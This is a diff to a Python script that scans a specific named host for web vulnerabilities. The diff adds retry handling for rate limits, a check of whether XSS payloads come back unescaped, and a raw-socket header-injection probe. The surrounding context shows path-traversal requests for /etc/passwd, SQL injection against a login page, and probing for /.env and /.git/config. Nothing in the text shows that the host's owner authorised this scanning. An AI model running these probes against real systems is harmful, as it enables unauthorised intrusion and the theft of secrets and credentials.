@@ -1,6 +1,7 @@
 #!/usr/bin/env python3
 import http.client
 import itertools
+import time
 
 HOST = "ik1-217-78620.vs.sakura.ne.jp"
 PORT = 8080
@@ -10,14 +11,21 @@ _counter = itertools.count()
 def req(method, path, body=None, headers=None):
     headers = dict(headers or {})
     headers.setdefault("User-Agent", f"vuln-scan-{next(_counter)}")
-    conn = http.client.HTTPConnection(HOST, PORT, timeout=10)
-    try:
-        conn.request(method, path, body=body, headers=headers)
-        resp = conn.getresponse()
-        data = resp.read()
-        return resp.status, {k: v for k, v in resp.getheaders()}, data
-    finally:
-        conn.close()
+    for attempt in range(2):
+        conn = http.client.HTTPConnection(HOST, PORT, timeout=10)
+        try:
+            conn.request(method, path, body=body, headers=headers)
+            resp = conn.getresponse()
+            data = resp.read()
+            status = resp.status
+            resp_headers = {k.lower(): v for k, v in resp.getheaders()}
+        finally:
+            conn.close()
+        if status == 429 and attempt == 0:
+            print("    [rate limited] waiting 61s for window reset...")
+            time.sleep(61)
+            continue
+        return status, resp_headers, data
 
 
 def check(name, method, path, body=None, headers=None):
@@ -34,7 +42,7 @@ print("== security headers ==")
 status, hdrs, data = check("root", "GET", "/")
 for h in ["Server", "X-Frame-Options", "Content-Security-Policy",
           "X-Content-Type-Options", "Strict-Transport-Security", "Referrer-Policy"]:
-    print(f"    {h}: {hdrs.get(h, '(missing)')}")
+    print(f"    {h}: {hdrs.get(h.lower(), '(missing)')}")
 
 print("== path traversal ==")
 for p in ["/../../etc/passwd", "/..%2f..%2fetc%2fpasswd",
@@ -47,8 +55,13 @@ for m in ["OPTIONS", "PUT", "DELETE", "TRACE", "PATCH"]:
     check("method", m, "/")
 
 print("== xss ==")
-check("xss", "GET", "/admin/auth?sid=%3Cscript%3Ealert(1)%3C/script%3E&stage=1")
-check("xss2", "GET", "/admin/auth?sid=%22%3E%3Cimg%20src=x%20onerror=alert(1)%3E&stage=1")
+for sid in ["%3Cscript%3Ealert(1)%3C/script%3E",
+            "%22%3E%3Cimg%20src=x%20onerror=alert(1)%3E"]:
+    status, hdrs, data = check("xss", "GET", f"/admin/auth?sid={sid}&stage=1")
+    if data:
+        raw_reflected = b"<script>alert(1)</script>" in data or b"<img src=x onerror=" in data
+        escaped = b"&lt;script&gt;" in data or b"&lt;img" in data
+        print(f"    raw_reflected={raw_reflected} escaped={escaped}")
 
 print("== sqli (fake login) ==")
 check("sqli", "POST", "/admin/login.php",
@@ -62,4 +75,21 @@ for p in ["/robots.txt", "/.env", "/.git/config", "/.git/HEAD", "/config.php",
     check("enum", "GET", p)
 
 print("== header injection ==")
-check("hdr", "GET", "/", headers={"X-Forwarded-For": "127.0.0.1\r\nX-Injected: 1"})
+try:
+    import socket
+    s = socket.create_connection((HOST, PORT), timeout=10)
+    raw = (
+        b"GET / HTTP/1.1\r\n"
+        b"Host: " + HOST.encode() + b"\r\n"
+        b"X-Forwarded-For: 127.0.0.1\r\n"
+        b"X-Injected: 1\r\n"
+        b"Connection: close\r\n\r\n"
+    )
+    s.sendall(raw)
+    data = s.recv(8192)
+    s.close()
+    first = data.split(b"\r\n", 1)[0].decode(errors="replace")
+    reflected = b"X-Injected" in data
+    print(f"[hdr] raw socket -> {first} (reflected={reflected})")
+except Exception as ex:
+    print(f"[hdr] raw socket error: {ex}")
